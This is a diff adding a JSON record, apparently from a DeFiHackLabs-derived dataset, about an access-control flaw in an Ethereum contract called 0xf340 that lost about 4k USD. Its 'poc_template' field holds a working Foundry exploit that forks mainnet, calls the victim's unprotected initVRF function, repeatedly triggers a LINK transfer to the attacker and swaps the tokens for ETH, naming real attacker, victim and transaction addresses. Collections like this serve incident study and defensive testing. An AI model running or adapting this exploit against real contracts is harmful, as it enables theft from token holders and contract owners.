@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250827_0xf340",
+  "slug": "0xf340_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "0xf340",
+  "attack_date": "2025-08-27",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "0xf340 - Access Control - Lost: 4k USD - Lost: 4k USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 4k USD\n// Attacker : https://etherscan.io/address/0xda97a086fc74b20c88bd71e12e365027e9ec2d24\n// Attack Contract : https://etherscan.io/address/0xd76c5305d0672ce5a2cdd1e8419b900410ea1d36\n// Vulnerable Contract : https://etherscan.io/address/0xf340bd3eb3e82994cff5b8c3493245edbce63436\n// Attack Tx : https://etherscan.io/tx/0x103b4550a1a2bdb73e3cb5ea484880cd8bed7e4842ecdd18ed81bf67ed19e03c\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xf340bd3eb3e82994cff5b8c3493245edbce63436#code\n\n// @Analysis\n// Post-mortem : https://t.me/defimon_alerts/1733\n// Twitter Guy : N/A\n// Hacking God : https://t.me/defimon_alerts/1733\n\ncontract Contract0xf340 is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 23232613 - 1;\n\n    IWETH weth = IWETH(payable(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2));\n    IERC20 link = IERC20(0x514910771AF9Ca656af840dff83E8264EcF986CA);\n    Ivictim victim = Ivictim(0xF340bd3eB3E82994CfF5B8C3493245EDbcE63436);\n    IUniswapV2Router router = IUniswapV2Router(payable(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D));\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        fundingToken = address(0);\n    }\n\n    function testExploit() public balanceLog {\n\n       //The victim contract (0xf340) lacks access control in its initVRF function allowing\n       //an attacker to set an address into storage and calling the function 0x607d60e6 with \n       //a 0 ether value which transfers LINK to that address set by the attacker.\n       victim.initVRF(address(this), address(link));\n\n       uint256 slot = 0 ether;\n       for (uint256 i = 0; i < 80; i++) {\n        (bool success, ) = address(victim).call(\n            abi.encodeWithSelector(\n                bytes4(0x607d60e6),\n                slot\n            )\n        );\n        require(success, \"call failed\");\n       }\n\n       uint256 attackerLinkBal = link.balanceOf(address(this));\n       link.approve(address(router), attackerLinkBal);\n\n       address[] memory path = new address[](2);\n       path[0] = address(link);\n       path[1] = address(weth);\n       router.swapExactTokensForETH(attackerLinkBal, 1, path, address(this), block.timestamp + 300);\n\n\n    }\n\n    fallback() external payable {}\n}\n\n    interface Ivictim {\n        function initVRF(address arg0, address arg1) external;\n\n\n    }\n\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-08/0xf340_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "4k USD"
+  }
+}
